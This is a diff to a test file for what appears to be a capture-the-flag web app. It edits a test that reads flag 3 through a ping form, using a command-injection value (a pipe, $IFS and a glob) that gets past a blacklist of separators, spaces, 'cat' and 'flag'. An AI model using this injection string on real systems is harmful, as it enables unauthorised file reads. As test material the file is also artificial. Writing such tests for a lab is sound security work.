@@ -72,5 +72,6 @@ test('3: the blacklist refuses ; & space cat and flag', async () => {
 test('3: a pipe, $IFS and a glob read flag 3', { skip: !posix && 'needs a POSIX shell' }, async () => {
   const c = await adminByInjection();
   const dir = require('path').dirname(process.env.SERVER_FLAG_FILE);
-  assert.equal(flagIn(await ping(c, `127.0.0.1|head$IFS${dir}/fl*`)), flag(3));
+  // The page may also show the flash message of the admin login (flag 1): look for flag 3 itself.
+  assert.ok((await ping(c, `127.0.0.1|head$IFS${dir}/fl*`)).includes(flag(3)));
 });
